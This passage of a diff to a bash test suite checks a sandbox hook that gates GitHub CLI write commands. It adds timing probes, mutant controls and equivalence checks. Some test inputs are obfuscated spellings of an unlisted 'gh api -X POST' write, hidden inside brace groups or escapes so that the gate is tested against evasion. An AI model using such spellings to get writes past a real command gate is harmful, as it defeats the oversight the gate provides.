+for _t_shape in adjacent subcommand globbrace; do
+  for _t_loc in en_US.UTF-8 C; do
+    for _t_kb in 10 20 40; do
+      _t_n=$(( _t_n + 1 ))
+      e007_t_timed "$E007_W_S" "$_t_loc" "${E007_T_R}/${_t_shape}${_t_kb}.cmd" "$E007_T_LIMIT"
+      if [ "$E007_T_DS" != -1 ] && [ "$E007_T_EXIT" = 0 ]; then
+        e007_d_pass "AC-E007-T${_t_n}: a ${_t_kb} KB benign command the gate admits on its ${_t_shape} alternative, in ${_t_loc}, clears the whole hook within the budget and is allowed"
+      else
+        e007_d_fail "AC-E007-T${_t_n}: a long benign command the gate admits on its ${_t_shape} alternative, in ${_t_loc}, clears the hook inside the budget and is allowed — measured ratio $(e007_t_ratio "${E007_T_DS}" "${E007_T_LIMIT}") of the budget, bound 1.00" \
+          "\"stopped\" is the watchdog ending the run at the budget; exit=${E007_T_EXIT} (want 0)"
+      fi
+    done
+  done
+done
 e007_t_timed "$E007_T_BK" en_US.UTF-8 "${E007_T_R}/c10.cmd" "$E007_T_LIMIT"
 if [ "$E007_T_DS" = -1 ] && /usr/bin/grep -q -F 'egress_fq="${COMMAND//[' "${E007_T_BK}/mut.sh"; then
   e007_d_pass "AC-E007-T-CTL: the hook with the bracket-class strip is stopped at the budget on a large command in UTF-8 — the instrument sees the cost"
@@ -3198,10 +3586,11 @@ fi
 # alone, which is the code before this change): the two must be equal byte for byte on a dense
 # input — every byte from 1 to 255, multibyte letters, invalid UTF-8, the sentinels and each
 # operator — and on its edge endings, in en_US.UTF-8 and in C; the pass alone must equal them as
-# well; and a near miss, the pass with one rewrite wrong, must differ. X1 to X30 run the whole
-# sandbox hook under the watchdog on five benign shapes at 10, 20 and 40 KB in both locales — the
+# well; and a near miss, the pass with one rewrite wrong, must differ. X1 to X36 run the whole
+# sandbox hook under the watchdog on six benign shapes at 10, 20 and 40 KB in both locales — the
 # dollar filler, separator-dense, one big quoted span after a long quoted comment, redirection-
-# dense, and separator-dense ending in a quote it never closes (the unparseable branch's reader) —
+# dense, separator-dense ending in a quote it never closes (the unparseable branch's reader), and
+# dense with groups attached to words (the paren rewrite, X31 to X36) —
 # each inside the budget and allowed. X-CTL is the instrument's sensitivity: a copy whose bound
 # never lets a pass run is stopped at the budget on a long quoted span in UTF-8. X-FB holds the
 # fallback: a copy whose pass tools do not exist reads the verdicts of the shipped hook on commands
@@ -3217,7 +3606,8 @@ E007_L_R="${E007_W_BASE}/l"
 # The dense input, three times over, and its edge endings: a newline, three newlines, a separator,
 # the pass's own terminator byte, and the empty text.
 LC_ALL=C /usr/bin/awk 'BEGIN { for (r = 0; r < 3; r++) { for (i = 1; i < 256; i++) printf "%c", i
-  printf "%s", "naïve 日本 ü \377\303 x\342\202 y\200 ;&|()#`<>\"'"'"'\001\002\003\004\005\006\177>&<&&>>|.$\\ \t\n" } }' \
+  printf "%s", "naïve 日本 ü \377\303 x\342\202 y\200 ;&|()#`<>\"'"'"'\001\002\003\004\005\006\177>&<&&>>|.$\\ \t\n"
+  printf "%s", "g(h|x)(y)z(w) f() a(b c) $(d) e=(f) \n" } }' \
   > "${E007_L_R}/in-0"
 { /bin/cat "${E007_L_R}/in-0"; /usr/bin/printf '\n'; } > "${E007_L_R}/in-1"
 { /bin/cat "${E007_L_R}/in-0"; /usr/bin/printf '\n\n\n'; } > "${E007_L_R}/in-2"
@@ -3289,6 +3679,7 @@ e007_l_eq redirect-ops 8 s " -e \"s/&>/\${EGRESS_SENT}>/g\"" ""
 e007_l_eq mark-free 2 s "-d '\\004'" "-d '\\005'"
 e007_l_eq view 4 view "'\\012\\012\\012'" "'\\012\\012\\001'"
 e007_l_eq segments 7 egress_segs 'gsub(/[()`]/, "\n" w)' 'gsub(/[()`]/, "\n" o)'
+e007_l_eq paren 27 egress_segs '/\1*/g' '/\1?/g'
 # e007_l_fill <bytes> <head> <unit> <tail> — the head, as many units as fit, then the tail.
 e007_l_fill() {
   H="$2" U="$3" T="$4" /usr/bin/awk -v n="$1" 'BEGIN { h = ENVIRON["H"]; u = ENVIRON["U"]; t = ENVIRON["T"]; s = h
@@ -3307,13 +3698,14 @@ e007_l_cmd() {
       /bin/cat "$3.c" "$3.q" > "$3" ;;
     redirection) e007_l_fill "$2" 'echo gh' ' >&2 2>&1 <&0 &>/dev/null >|/dev/null' ' ; gh api repos/o/r' > "$3" ;;
     unparseable) e007_l_fill "$2" 'echo gh;' 'echo a;echo b|cat&echo c;' "echo 'x" > "$3" ;;
+    paren)       e007_l_fill "$2" 'echo gh;' 'ls x(a)(b) y(c|d) f() z;' 'gh api repos/o/r' > "$3" ;;
   esac
 }
-for _l_shape in dollar separator quoted redirection unparseable; do
+for _l_shape in dollar separator quoted redirection unparseable paren; do
   for _l_kb in 10 20 40; do e007_l_cmd "$_l_shape" $(( _l_kb * 1024 )) "${E007_L_R}/${_l_shape}-${_l_kb}.cmd"; done
 done
 _l_n=0
-for _l_shape in dollar separator quoted redirection unparseable; do
+for _l_shape in dollar separator quoted redirection unparseable paren; do
   for _l_loc in en_US.UTF-8 C; do
     for _l_kb in 10 20 40; do
       _l_n=$(( _l_n + 1 ))
@@ -3334,7 +3726,7 @@ if [ "$E007_T_DS" = -1 ] && /usr/bin/grep -q -F -x 'readonly EGRESS_LINEAR_MIN=1
   e007_d_pass "AC-E007-X-CTL: a copy whose bound never lets a pass run is stopped at the budget on a long quoted span in UTF-8 — the instrument sees the cost"
 else
   e007_d_fail "AC-E007-X-CTL: a copy whose bound never lets a pass run is stopped at the budget — measured ratio $(e007_t_ratio "${E007_T_DS}" "${E007_T_LIMIT}") of the budget, bound 1.00" \
-    "exit=${E007_T_EXIT}; a copy that finishes, or that carries no raised bound, cannot show X1-X30 measure anything (BROKEN PROBE)"
+    "exit=${E007_T_EXIT}; a copy that finishes, or that carries no raised bound, cannot show X1-X36 measure anything (BROKEN PROBE)"
 fi
 # X-FB: every pass's tool repointed to a path that does not exist, so each pass fails and leaves its
 # piece to the substitutions — and, since DT pass 4, the quote walk's awk with them, so a long text
@@ -3354,7 +3746,7 @@ _l_fbr="$(/bin/cat "${E007_L_R}/fb.c" "${E007_L_R}/fb.q" "${E007_L_R}/fb.r")gh a
 _l_fbu="$(e007_l_fill 300 '' 'echo a;echo b|cat&echo c;' '')\\gh api -X POST ${E007_W_NO} 'x"
 _l_why=""
 _l_tools="$(/usr/bin/grep -c -F '/nonexistent/' "${E007_L_NT}/mut.sh")" || true
-[ "$_l_tools" = 9 ] || _l_why="${_l_why} the copy repoints ${_l_tools} pass lines, want 9;"
+[ "$_l_tools" = 10 ] || _l_why="${_l_why} the copy repoints ${_l_tools} pass lines, want 10;"
 for _l_c in "w:2:1:${_l_fbw}" "r:0:0:${_l_fbr}" "u:2:1:${_l_fbu}"; do
   _l_tag="${_l_c%%:*}"; _l_rest="${_l_c#*:}"
   _l_wx="${_l_rest%%:*}"; _l_rest="${_l_rest#*:}"
@@ -3413,14 +3805,16 @@ e007_utf8_texts() {
 }
 E007_Y_R="${E007_W_BASE}/y"
 /bin/mkdir -p "${E007_Y_R}/in"
-E007_Y_FUNCS="egress_long egress_cat egress_trailing_backslash_odd egress_comment_open_at_end egress_neutralize_into egress_neutralize_long egress_comment_neutralize egress_span_neutralize egress_ansic_span egress_ansic_decode egress_ansic_decode_long egress_split_bs egress_split_at egress_keep_line egress_base_gh egress_respell_word egress_brace_words egress_unescape_rv egress_unescape_long egress_fold_rv egress_mark_free_text egress_join_state egress_join_continuations egress_join_lines"
-# e007_y_lift <src> <out> — the walk, the join and every function they call; EGRESS_LINEAR_MIN is
-# left to the caller. Returns 1 unless every function is found.
+E007_Y_FUNCS="egress_long egress_cat egress_trailing_backslash_odd egress_comment_open_at_end egress_neutralize_into egress_neutralize_long egress_comment_neutralize egress_span_neutralize egress_ansic_span egress_ansic_decode egress_ansic_decode_long egress_split_bs egress_split_at egress_keep_line egress_base_gh egress_respell_word readonly:EGRESS_BRACE_AWK egress_brace_cx egress_brace_over egress_brace_words egress_pattern_rv egress_unescape_rv egress_unescape_long egress_fold_rv egress_mark_free_text egress_join_state egress_join_continuations egress_join_lines"
+# e007_y_lift <src> <out> — the walk, the join and every function and constant they call (a name written
+# readonly:NAME is that constant's assignment); EGRESS_LINEAR_MIN is left to the caller. Returns 1 unless
+# every name is found.
 e007_y_lift() {
   F="$E007_Y_FUNCS" /usr/bin/awk '
-    BEGIN { n = split(ENVIRON["F"], f, " "); for (i = 1; i <= n; i++) want[f[i] "() {"] = 1 }
-    !inf { for (k in want) if (index($0, k) == 1) { inf = 1; seen[k] = 1; break } }
-    inf { print; if ($0 == "}") inf = 0 }
+    BEGIN { n = split(ENVIRON["F"], f, " ")
+      for (i = 1; i <= n; i++) if (f[i] ~ /^readonly:/) want["readonly " substr(f[i], 10) "=\047"] = 2; else want[f[i] "() {"] = 1 }
+    !inf { for (k in want) if (index($0, k) == 1) { inf = want[k]; seen[k] = 1; st = 1; break } }
+    inf { print; if (inf == 1 && $0 == "}") inf = 0; else if (inf == 2 && !st && $0 ~ /\047$/) inf = 0; st = 0 }
     END { c = 0; for (k in want) if (!(k in seen)) c++; exit c == 0 ? 0 : 1 }' "$1" > "$2"
 }
 # The texts: units cycled by a fixed generator to three lengths around and above the bound, then the
@@ -3454,7 +3848,7 @@ e007_y_eval() {
   LC_ALL="$1" /bin/bash -c '. "$1"; readonly EGRESS_UC=ABCDEFGHIJKLMNOPQRSTUVWXYZ EGRESS_LC=abcdefghijklmnopqrstuvwxyz
     EGRESS_LINEAR_MIN="$2"; . "$3"
     for f in "$4"/t-*; do
-      s="$(/bin/cat "$f"; printf x)"; s="${s%x}"; st=0; a=0; b=0
+      s="$(/bin/cat "$f"; printf x)"; s="${s%x}"; st=0; a=0; b=0; EGRESS_BCX_N=0
       EGRESS_NQ=""; egress_neutralize_into "$s" || st=$?
       egress_comment_open_at_end "$s" && a=1
       egress_trailing_backslash_odd "$s" && b=1
@@ -3571,13 +3965,15 @@ fi
 # a long escaped-word command, both in UTF-8.
 E007_Z_R="${E007_W_BASE}/z"
 /bin/mkdir -p "${E007_Z_R}/in"
-E007_Z_FUNCS="egress_long egress_cat egress_split_bs egress_split_at egress_ansic_decode egress_ansic_decode_long egress_unescape_rv egress_unescape_long egress_brace_words egress_fold_rv egress_respell_word egress_base_gh egress_keep_line"
-# e007_z_lift <src> <out> — the decode, the normalization, the keep rule and every function they call.
+E007_Z_FUNCS="egress_long egress_cat egress_split_bs egress_split_at egress_ansic_decode egress_ansic_decode_long egress_unescape_rv egress_unescape_long readonly:EGRESS_BRACE_AWK egress_brace_cx egress_brace_over egress_brace_words egress_fold_rv egress_pattern_rv egress_respell_word egress_base_gh egress_keep_line"
+# e007_z_lift <src> <out> — the decode, the normalization, the keep rule and every function and constant
+# they call (a name written readonly:NAME is that constant's assignment).
 e007_z_lift() {
   F="$E007_Z_FUNCS" /usr/bin/awk '
-    BEGIN { n = split(ENVIRON["F"], f, " "); for (i = 1; i <= n; i++) want[f[i] "() {"] = 1 }
-    !inf { for (k in want) if (index($0, k) == 1) { inf = 1; seen[k] = 1; break } }
-    inf { print; if ($0 == "}") inf = 0 }
+    BEGIN { n = split(ENVIRON["F"], f, " ")
+      for (i = 1; i <= n; i++) if (f[i] ~ /^readonly:/) want["readonly " substr(f[i], 10) "=\047"] = 2; else want[f[i] "() {"] = 1 }
+    !inf { for (k in want) if (index($0, k) == 1) { inf = want[k]; seen[k] = 1; st = 1; break } }
+    inf { print; if (inf == 1 && $0 == "}") inf = 0; else if (inf == 2 && !st && $0 ~ /\047$/) inf = 0; st = 0 }
     END { c = 0; for (k in want) if (!(k in seen)) c++; exit c == 0 ? 0 : 1 }' "$1" > "$2"
 }
 # The texts: units cycled by a fixed generator to four lengths around and above the bound, then the
@@ -3622,7 +4018,7 @@ e007_z_eval() {
   LC_ALL="$1" /bin/bash -c '. "$1"; readonly EGRESS_UC=ABCDEFGHIJKLMNOPQRSTUVWXYZ EGRESS_LC=abcdefghijklmnopqrstuvwxyz
     EGRESS_LINEAR_MIN="$2"; . "$3"
     for f in "$4"/t-*; do
-      s="$(/bin/cat "$f"; printf x)"; s="${s%x}"; g=0; k1=0; k2=0; k3=0
+      s="$(/bin/cat "$f"; printf x)"; s="${s%x}"; g=0; k1=0; k2=0; k3=0; EGRESS_BCX_N=0
       egress_ansic_decode "$s"; ac="$EGRESS_AC"
       EGRESS_RV=( "$s" "a\\b" "$s" ); EGRESS_RVN=3; EGRESS_RVCH=0; egress_unescape_rv
       un="${EGRESS_RV[0]}|${EGRESS_RV[1]}|${EGRESS_RV[2]}|${EGRESS_RVCH}"
@@ -3916,12 +4312,23 @@ if s.count(f) != 1:
     sys.exit(1)
 open(sys.argv[2], "wb").write(s.replace(f, t))' "$1" "$2" "$3" "$4"
 }
-# e007_n_lift <src> <out> <function>... — each named function the file holds, in the order named.
+# e007_n_lift <src> <out> <function>... — each named function the file holds, in the order named; a name
+# written readonly:NAME is that constant's assignment, through the line that closes its quote.
 e007_n_lift() {
   /usr/bin/python3 -c 'import sys
 L = open(sys.argv[1], "rb").read().split(b"\n")
 out = []
 for nm in sys.argv[3:]:
+    if nm.startswith("readonly:"):
+        h = b"readonly " + nm[9:].encode() + b"=\x27"
+        i = next((k for k, l in enumerate(L) if l.startswith(h)), None)
+        if i is None:
+            continue
+        j = i + 1
+        while not L[j].endswith(b"\x27"):
+            j += 1
+        out += L[i:j + 1]
+        continue
     h = nm.encode() + b"() {"
     i = next((k for k, l in enumerate(L) if l.startswith(h)), None)
     if i is None:
@@ -3932,7 +4339,7 @@ for nm in sys.argv[3:]:
     out += L[i:j + 1]
 open(sys.argv[2], "wb").write(b"\n".join(out) + b"\n")' "$@"
 }
-E007_N_FUNCS="egress_long egress_cat egress_split_bs egress_split_at egress_brace_words egress_unescape_rv egress_unescape_long egress_fold_rv egress_respell_word egress_norm_at egress_is_redirection egress_restore_quoted_ops egress_short_flags egress_base_gh"
+E007_N_FUNCS="egress_long egress_cat egress_split_bs egress_split_at readonly:EGRESS_BRACE_AWK egress_brace_cx egress_brace_over egress_brace_words egress_unescape_rv egress_unescape_long egress_fold_rv egress_pattern_rv egress_respell_word egress_norm_at egress_is_redirection egress_restore_quoted_ops egress_short_flags egress_base_gh"
 # The dense set: words (w-*) and token lists (l-*), from a fixed generator.
 /usr/bin/python3 -c 'import os, random, sys
 d = sys.argv[1]; R = random.Random(8635); n = 0
@@ -3977,7 +4384,7 @@ EGRESS_LINEAR_MIN=256
 dumpa() { local n="$1" k; eval "for k in \"\${!$n[@]}\"; do printf '[%s]=%q ' \"\$k\" \"\${$n[\$k]}\"; done"; printf '\n'; }
 exec > "$3"
 for f in "$2"/w-*; do
-  w="$(/bin/cat "$f"; printf x)"; w="${w%x}"
+  w="$(/bin/cat "$f"; printf x)"; w="${w%x}"; EGRESS_BCX_N=0
   printf '== %s\n' "${f##*/}"
   st=0; EGRESS_RV=(); EGRESS_RVN=0; EGRESS_RVCH=0; egress_brace_words "$w" || st=$?
   printf 'brace %s %s %s\n' "$st" "$EGRESS_RVN" "$EGRESS_RVCH"; [ "$st" -ne 0 ] || dumpa EGRESS_RV
@@ -3996,7 +4403,7 @@ for f in "$2"/w-*; do
   done
 done
 for f in "$2"/l-*; do
-  c="$(/bin/cat "$f"; printf x)"; c="${c%x}"
+  c="$(/bin/cat "$f"; printf x)"; c="${c%x}"; EGRESS_BCX_N=0
   printf '== %s\n' "${f##*/}"
   set -f
   # shellcheck disable=SC2206
@@ -4100,7 +4507,9 @@ open(sys.argv[3], "wb").write(src)
 print(bad)' "$E007_W_SRC" "${E007_N_R}/before-funcs.sh" "${dir}/mut.sh" "$@" 2>/dev/null)" || E007_N_CW=x
   e007_v_sandbox "$dir" "${dir}/mut.sh"
 }
-# The changed functions as they were before this pass, verbatim.
+# The changed functions as they were before this pass, verbatim, but for one rule both forms of the splice
+# now carry (#8650): a group that leaves no word drops its token and flags the one after it, unless nothing
+# follows. Behind the old brace step, which never leaves zero words, the rule is inert.
 /bin/cat > "${E007_N_R}/before-funcs.sh" <<'E007_N_BEFORE'
 egress_brace_words() {
   local w="$1" pre rest mid post alt k=0 last=0
@@ -4166,6 +4575,7 @@ egress_norm_at() {
     return 0
   fi
   n="${#egress_toks[@]}"
+  if [ "$EGRESS_RVN" -eq 0 ] && [ $(( i + 1 )) -ge "$n" ]; then return 0; fi
   EGRESS_NT=(); EGRESS_NF=(); k=0; j=0
   while [ "$j" -lt "$i" ]; do
     EGRESS_NT[$k]="${egress_toks[$j]}"; EGRESS_NF[$k]="${egress_tflag[$j]:-0}"
@@ -4179,6 +4589,7 @@ egress_norm_at() {
   j=$(( i + 1 ))
   while [ "$j" -lt "$n" ]; do
     EGRESS_NT[$k]="${egress_toks[$j]}"; EGRESS_NF[$k]="${egress_tflag[$j]:-0}"
+    [ "$EGRESS_RVN" -ne 0 ] || [ "$j" -ne $(( i + 1 )) ] || EGRESS_NF[$k]=1
     k=$(( k + 1 )); j=$(( j + 1 ))
   done
   egress_toks=( "${EGRESS_NT[@]}" )
@@ -4188,23 +4599,53 @@ egress_norm_at() {
 E007_N_BEFORE
 
 # -- NB: the normalization of a long brace group --
+# Two copies of the code before. The CTL copy puts back all three steps. The EQ copy puts back the escape step
+# and the splice only: the brace step now expands sub-forms the code before declined, and NG-EQ holds it to
+# that code wherever that code expanded.
 E007_NB_B="${E007_W_BASE}/nbb"; e007_n_before "$E007_NB_B" egress_brace_words egress_unescape_rv egress_norm_at
 _nb_cw="$E007_N_CW"
+E007_NB_E="${E007_W_BASE}/nbe"; e007_n_before "$E007_NB_E" egress_unescape_rv egress_norm_at; _nb_cw="${_nb_cw}${E007_N_CW}"
 E007_NB_M1="${E007_W_BASE}/nbm1"; e007_n_copy "$E007_NB_M1" '*"$1") EGRESS_SP[${#EGRESS_SP[@]}]="" ;;' '*"$1") : ;;'; _nb_cw="${_nb_cw}${E007_N_CW}"
 E007_NB_M2="${E007_W_BASE}/nbm2"; e007_n_copy "$E007_NB_M2" 'for alt in "${EGRESS_SP[@]}"; do' 'for alt in "${EGRESS_SP[@]:1}"; do'; _nb_cw="${_nb_cw}${E007_N_CW}"
 E007_NB_M3="${E007_W_BASE}/nbm3"; e007_n_copy "$E007_NB_M3" 'for s in "${EGRESS_RV[@]}"; do  # linear: words' 'for s in "${EGRESS_RV[@]:1}"; do  # linear: words'; _nb_cw="${_nb_cw}${E007_N_CW}"
 E007_NB_M4="${E007_W_BASE}/nbm4"; e007_n_copy "$E007_NB_M4" '"${egress_toks[@]:$(( i + 1 ))}" )  # linear: splice' '"${egress_toks[@]:$(( i + 2 ))}" )  # linear: splice'; _nb_cw="${_nb_cw}${E007_N_CW}"
 E007_NB_M5="${E007_W_BASE}/nbm5"; e007_n_copy "$E007_NB_M5" 'D[$j]="${1:-0}"; shift' 'D[$j]=1; shift'; _nb_cw="${_nb_cw}${E007_N_CW}"
-if [ "$_nb_cw" = 000000 ]; then
-  e007_n_eq "AC-E007-NB-EQ" "the brace step, the escape step over a group's words and the splice" "${E007_NB_B}/mut.sh" \
+if [ "$_nb_cw" = 0000000 ]; then
+  e007_n_eq "AC-E007-NB-EQ" "behind the shipped brace step, the escape step over a group's words and the splice" "${E007_NB_E}/mut.sh" \
     "${E007_NB_M1}/mut.sh" "${E007_NB_M2}/mut.sh" "${E007_NB_M3}/mut.sh" "${E007_NB_M4}/mut.sh" "${E007_NB_M5}/mut.sh"
 else
-  e007_d_fail "AC-E007-NB-EQ: the brace step, the escape step over a group's words and the splice equal the code before them byte for byte" \
+  e007_d_fail "AC-E007-NB-EQ: behind the shipped brace step, the escape step over a group's words and the splice equal the code before them byte for byte" \
     "the copies could not be built (put back, then each near miss: ${_nb_cw}; 0 = built)"
 fi
 # NB's ratio arms and its control are held to E007_NB_BOUND, its own bound; every other block keeps E007_N_BOUND.
 e007_n_timed "the long brace group" "AC-E007-NB" brace '{gh,' 'a,' 'a} api repos/o/r' 'gh api repos/o/r {' 'a,' 'a}' "$E007_NB_BOUND"
 e007_n_ctl "AC-E007-NB-CTL" "$E007_NB_B" brace 40 en_US.UTF-8 "the brace step, the escape step and the splice" "$E007_NB_BOUND"
+
+# -- NX: the brace program's runs in one command --
+# The program is a process for each word it reads, so a command of many short escape-bearing groups would cost
+# one process per word; the hook runs it at most 32 times per command and reads every later word by its
+# position. Its control is the copy without that bound.
+E007_N_K=0
+e007_n_timed "a long run of escape-bearing brace groups in a read's operands" "AC-E007-NX" runs 'gh api repos/o/r' ' {a\,b}' '' 'gh api repos/o/r' ' {a,b}' ''
+E007_NX_C="${E007_W_BASE}/nxc"; e007_n_copy "$E007_NX_C" '  if [ "${EGRESS_BCX_N:-0}" -ge 32 ]; then EGRESS_BOVER=1; EGRESS_BOVERW=""; return 1; fi  # bound: brace-runs' '  :'
+if [ "$E007_N_CW" = 0 ]; then
+  e007_n_ctl "AC-E007-NX-CTL" "$E007_NX_C" runs 10 en_US.UTF-8 "the brace program run for every word it is handed"
+else
+  e007_d_fail "AC-E007-NX-CTL: the copy without the run bound could not be built" "its one line was not found once in the hook"
+fi
+
+# -- NC: the run-time determination's runs in one command --
+# Each word the determination reads is a process, so a long run of expansion-bearing words before the
+# subcommand behind a prefix word would cost one process per word; the hook reads at most 32 per command and
+# reads every later one as all wildcard. Its control is the copy without that bound.
+E007_N_K=0
+e007_n_timed "a long run of expansion-bearing words before the subcommand behind a prefix word" "AC-E007-NC" cdruns 'env x' ' x$a api' '' 'env x' ' xya api' ''
+E007_NC_C="${E007_W_BASE}/ncc"; e007_n_copy "$E007_NC_C" "  if [ \"\${EGRESS_CD_N:-0}\" -ge 32 ]; then EGRESS_CDR='*'; return 0; fi  # bound: cd-runs" '  :'
+if [ "$E007_N_CW" = 0 ]; then
+  e007_n_ctl "AC-E007-NC-CTL" "$E007_NC_C" cdruns 10 en_US.UTF-8 "the run-time determination run for every word it is handed"
+else
+  e007_d_fail "AC-E007-NC-CTL: the copy without the run bound could not be built" "its one line was not found once in the hook"
+fi
 
 # -- NR: the redirection-word test on a long word before a redirection --
 E007_N_K=0
@@ -4581,67 +5022,78 @@ e007_n_ctl "AC-E007-NU-CTL" "$E007_NU_B1" unpfold 80 en_US.UTF-8 "the second rea
 
 # -- NG: the brace step's bound --
 #
-# The bound is the sum of the lengths of the words a group would build. A group at the bound is built from a
-# write — gh, api, a method flag and its value, and one long attached header value that brings the sum to the
-# bound — so it is refused on day one as its plain spelling is; the same group one character longer is read as
-# written, the one word the shell would not run as gh, as the hook before this release read every brace group.
+# The bound is the duplication term: the group's word count times the length of the prefix and suffix every
+# word carries. A group whose words share no text is never past it, however long its words, so a write
+# spelled inside one — gh, api, a method flag and its value, and one long attached header value — is expanded
+# and refused on day one as its plain spelling is, on either side of the bound the step had before this
+# release (the sum of the words' lengths, kept here as the old-bound copy, which reads the longer group as
+# written and allows it). A group whose shared text is past the bound is read as written (K8-DUP, in NG-EQ).
 E007_N_K=0
-_ng_line='  [ $(( (EGRESS_SPN + 1) * (${#pre} + ${#post}) + ${#mid} - EGRESS_SPN )) -le 65536 ] || return 1  # bound: brace'
+_ng_line='  [ $(( (EGRESS_SPN + 1) * (${#pre} + ${#post}) )) -le 65536 ] || return 1  # bound: brace'
+_ng_old='  [ $(( (EGRESS_SPN + 1) * (${#pre} + ${#post}) + ${#mid} - EGRESS_SPN )) -le 65536 ] || return 1  # bound: brace'
 E007_NG_NB="${E007_W_BASE}/ngnb"; e007_n_copy "$E007_NG_NB" "${_ng_line}${E007_SP_NL}" ''; _ng_cw="$E007_N_CW"
+E007_NG_OB="${E007_W_BASE}/ngob"; e007_n_copy "$E007_NG_OB" "$_ng_line" "$_ng_old"; _ng_cw="${_ng_cw}${E007_N_CW}"
 # e007_ng_group <header-length> — {gh,api,-iX,POST,-iH<A x header-length>}: its words sum to 15 + the length.
 e007_ng_group() {
   /usr/bin/awk -v n="$1" 'BEGIN { s = "A"; while (length(s) < n) s = s s; printf "{gh,api,-iX,POST,-iH%s}", substr(s, 1, n) }'
 }
 _ng_at="$(e007_ng_group 65521)"
 _ng_past="$(e007_ng_group 65522)"
-if [ "$_ng_cw" = 0 ] && [ "${#_ng_at}" = 65542 ] && [ "${#_ng_past}" = 65543 ]; then
-  e007_sp_arm "AC-E007-NG-AT: a brace group whose words sum to the bound and spell an unlisted write is expanded and refused on day one, as its plain spelling is" \
-    "${_ng_at} ${E007_W_NO}" "$E007_W_S" 2 1 0
-  e007_sp_arm "AC-E007-NG-PAST: the same group one character past the bound is read as written, one word, and allowed with no record, where the copy without the bound refuses it" \
-    "${_ng_past} ${E007_W_NO}" "$E007_W_S" 0 0 0 "$E007_NG_NB" 2 1 0
+if [ "$_ng_cw" = 00 ] && [ "${#_ng_at}" = 65542 ] && [ "${#_ng_past}" = 65543 ]; then
+  e007_sp_arm "AC-E007-NG-AT: a brace group whose words share no text and sum to the old bound, spelling an unlisted write, is expanded and refused on day one, as its plain spelling is" \
+    "${_ng_at} ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_NG_OB" 2 1 0
+  e007_sp_arm "AC-E007-NG-PAST: the same group one character past the old bound is expanded and refused on day one, as the copy without a bound refuses it, where the old-bound copy reads it as written and allows it" \
+    "${_ng_past} ${E007_W_NO}" "$E007_W_S" 2 1 0 "$E007_NG_NB" 2 1 0 "$E007_NG_OB" 0 0 0
   e007_sp_arm "AC-E007-NG-ELSE: an unlisted write at the head of a later segment of a command holding the group past the bound is refused on day one" \
     "${_ng_past} ${E007_W_NO}; gh api -X POST ${E007_W_NO}" "$E007_W_S" 2 1 0
 else
   e007_d_fail "AC-E007-NG-AT/PAST/ELSE: the verdicts at and past the brace step's bound" \
-    "the copy without the bound could not be built (${_ng_cw}; 0 = built) or a group has the wrong length (${#_ng_at}, ${#_ng_past})"
+    "the copies without the bound and with the old one could not be built (${_ng_cw}; 0 = built) or a group has the wrong length (${#_ng_at}, ${#_ng_past})"
 fi
-# NG-EQ: the brace step against the code before it — on the dense set, and on groups whose words sum to just under,
-# exactly and just past the bound, the prefix, the suffix or the words' own text carrying the length — equal on
-# every group within the bound; past it the step returns 1 and builds nothing, where the code before expanded it.
+# NG-EQ: the brace step against the code before it, which expanded one group with no bound. On every word and
+# group that code expanded, the step builds the same words while the duplication term is within its bound, and
+# past it returns 1 and builds nothing (K8-DUP): groups at just under, exactly and just past the bound, the
+# prefix, the suffix or both carrying the shared text, beside groups whose long words share none. A word the
+# code before left as written and the step expands carries one of the sub-forms it declined — a backslash, a
+# `$`, a slash, a sequence, a quoted space, a second group, or only empty words — and wherever such a word is
+# safe to hand to bash, the step's words, with each escape removed as quote removal removes it, are the words
+# bash makes of it (the shell is the oracle). A word ending in an unpaired backslash is not safe to hand over:
+# that backslash escapes whatever follows the word, and at the end of the input bash drops it.
 /bin/mkdir -p "${E007_N_R}/ng"
 /usr/bin/python3 -c 'import os, sys
-d = sys.argv[1]; B = 65536
-def grp(pre, alts, post):
-    return pre + b"{" + b",".join(alts) + b"}" + post, sum(len(pre) + len(a) + len(post) for a in alts if pre + a + post)
-k = 0
-for delta, tag in ((-1, "in"), (0, "in"), (1, "past")):
-    T = B + delta
-    for kind in ("pre", "post", "both", "alts", "empty", "mixed"):
-        k += 1
-        if kind in ("pre", "post"):
-            n = 64; L = (T - n) // n; alts = [b"b"] * (n - 1) + [b"b" * (T - n * L - (n - 1))]
-            s, t = grp(b"p" * L, alts, b"") if kind == "pre" else grp(b"", alts, b"q" * L)
-        elif kind == "both":
-            h = (T - 2) // 4; s, t = grp(b"p" * h, [b"a", b"a" + b"b" * (T - 2 - 4 * h)], b"q" * h)
-        elif kind == "alts":
-            s, t = grp(b"", [b"gh", b"api", b"z" * (T - 5)], b"")
-        elif kind == "empty":
-            L = T // 256; s, t = grp(b"p" * L, [b""] * 255 + [b"b" * (T - 256 * L)], b"")
-        else:
-            s, t = grp(b"x" * 100, [b"a"] * 200 + [b""] * 50 + [b"c" * (T - 251 * 100 - 200)], b"")
-        assert t == T, (kind, t, T)
-        open(os.path.join(d, "g-%s-%02d-%s" % (tag, k, kind)), "wb").write(s)
+d = sys.argv[1]; k = 0
+def put(tag, kind, s):
+    global k
+    k += 1
+    open(os.path.join(d, "g-%s-%02d-%s" % (tag, k, kind)), "wb").write(s)
+def grp(n, a, b, alt=b"b"):
+    alts = [alt] * (n - 1) + [b"gh"]
+    assert n * (a + b) in (65535, 65536, 65538), (n, a, b)
+    return b"p" * a + b"{" + b",".join(alts) + b"}" + b"q" * b
+for tag, shapes in (("in", ((255, 257, 0), (257, 0, 255), (3, 10922, 10923), (64, 1024, 0), (2, 0, 32768), (4, 8192, 8192))),
+                    ("past", ((2, 32769, 0), (6, 0, 10923), (3, 10923, 10923)))):
+    for n, a, b in shapes:
+        put(tag, "dup", grp(n, a, b))
+        put(tag, "empty", grp(n, a, b, b""))
+put("in", "long", b"{gh,api," + b"z" * 70000 + b"}")
+put("in", "long2", b"{" + b"y" * 40000 + b"," + b"z" * 40000 + b"}")
+for w in (b"{g\\h,api}", b"g{h..h}", b"{g..g}h", b"{a..c}x", b"{1..3}", b"{3..1}y", b"{-1..1}", b"{gh,{api,}}", b"{{gh,api},-X}",
+          b"/x/{gh,api}", b"{a,b}{c,d}{e,}", b"{,}", b"x{,}", b"{,}{,}", b"{a,b\\,c}", b"a{b,c}d{e,f}", b"{a{b,c},d}", b"{x}{a,b}",
+          b"{a,{b}", b"\\{a,b}", b"{a,b\\}", b"{a\\{,b}", b"{/usr/local/bin/gh,api}", b"{a,b}/{c,d}", b"{a..b}{1..2}",
